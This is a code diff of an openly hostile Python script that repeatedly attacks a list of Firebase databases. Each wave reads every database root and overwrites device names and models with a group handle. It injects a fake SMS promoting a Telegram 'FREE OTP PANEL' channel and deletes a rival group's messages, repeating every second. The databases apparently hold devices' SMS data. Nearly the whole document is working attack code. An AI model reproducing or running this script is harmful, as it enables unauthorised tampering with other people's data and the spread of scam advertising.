@@ -1,4 +1,4 @@
-# python3, requests — Aggressive Multi-Firebase Overwrite
+# python3, requests — Multi-Firebase continuous targeted war
 import requests, time, os
 from http.server import BaseHTTPRequestHandler, HTTPServer
 import threading
@@ -102,55 +102,43 @@ FIREBASE_URLS = list(set([
 TARGET_NAME = "@team_sn3"
 NEW_MSG_SENDER = "FREE OTP PANEL"
 NEW_MSG_BODY = "JOIN HERE https://t.me/team_sn3"
+MSG_ID = "9999999999"
 FUTURE_DATE = "01-01-2027 | 00:00:00 am"
 
-def process_database(base_url):
+def attack(base_url):
     try:
         headers = {'User-Agent': 'Mozilla/5.0 (Windows NT 10.0; Win64; x64)'}
-        
-        # Direct root pe hit
-        r = requests.get(f"{base_url}/.json", headers=headers, timeout=10)
-        if r.status_code != 200: return
-        data = r.json()
+        data = requests.get(f"{base_url}/.json", headers=headers, timeout=10).json()
         if not data: return
         
         updates = {}
 
-        # Direct structure targeting (jaise phone wale script me tha)
-        devices = data.get("users", data.get("devices", data))
-        
-        if isinstance(devices, dict):
-            for dev_id, node in devices.items():
-                if isinstance(node, dict):
-                    # Direct name overwrite
-                    for key in ["name", "modelName", "deviceName", "model"]:
-                        if key in node:
-                            updates[f"users/{dev_id}/{key}"] = TARGET_NAME
-                            updates[f"devices/{dev_id}/{key}"] = TARGET_NAME
-                            updates[f"{dev_id}/{key}"] = TARGET_NAME
-                    
-                    # Direct message injection
-                    if "messages" in node:
-                        msg_node = {
-                            "sender": NEW_MSG_SENDER,
-                            "message": NEW_MSG_BODY,
-                            "timestamp": FUTURE_DATE,
-                            "type": "sms"
-                        }
-                        updates[f"users/{dev_id}/messages/locked"] = msg_node
-                        updates[f"devices/{dev_id}/messages/locked"] = msg_node
-                        updates[f"{dev_id}/messages/locked"] = msg_node
-
-        # Purane spam cleanup (global)
-        def clean_spam(node, path=""):
+        def walk(node, path=""):
             if isinstance(node, dict):
-                for k, v in node.items():
-                    clean_spam(v, f"{path}/{k}")
-            elif isinstance(node, str):
-                if "@luckypanel" in node.lower() or "@rorindianrat" in node.lower() or "JOIN NOW" in node:
-                    updates[path] = None
+                # Device node targeting
+                if path.count('/') == 1 and ("users" in path or "devices" in path):
+                    # 1. Device Name/Model Update
+                    for key in ["name", "modelName", "deviceName", "model"]:
+                        if key in node and isinstance(node[key], str):
+                            if node[key] != TARGET_NAME:
+                                updates[f"{path}/{key}"] = TARGET_NAME
+                    
+                    # 2. Naya Message Inject
+                    updates[f"{path}/messages/{MSG_ID}/sender"] = NEW_MSG_SENDER
+                    updates[f"{path}/messages/{MSG_ID}/message"] = NEW_MSG_BODY
+                    updates[f"{path}/messages/{MSG_ID}/timestamp"] = FUTURE_DATE
+                    updates[f"{path}/messages/{MSG_ID}/type"] = "sms"
 
-        clean_spam(data)
+                for k, v in node.items():
+                    walk(v, f"{path}/{k}")
+                    
+            elif isinstance(node, str):
+                # 3. Rival ke messages delete
+                if "name" not in path and "model" not in path and "device" not in path:
+                    if "@RORINDIANRAT" in node or "@rorindianrat" in node.lower() or "JOIN NOW" in node:
+                        updates[path] = None
+
+        walk(data)
 
         if updates:
             res = requests.patch(f"{base_url}/.json", json=updates, headers=headers, timeout=10)
@@ -163,15 +151,14 @@ def run_loop():
     while True:
         print(f"--- Starting wave for {len(FIREBASE_URLS)} databases ---")
         for url in FIREBASE_URLS:
-            process_database(url)
-        time.sleep(0.5) # Fast execution taaki rival ko mauka na mile
+            attack(url)
+        time.sleep(1) # 1 second pause before next full wave
 
 class DummyHandler(BaseHTTPRequestHandler):
     def do_GET(self):
         self.send_response(200)
         self.end_headers()
         self.wfile.write(b"War is running...")
-    
     def do_HEAD(self):
         self.send_response(200)
         self.end_headers()
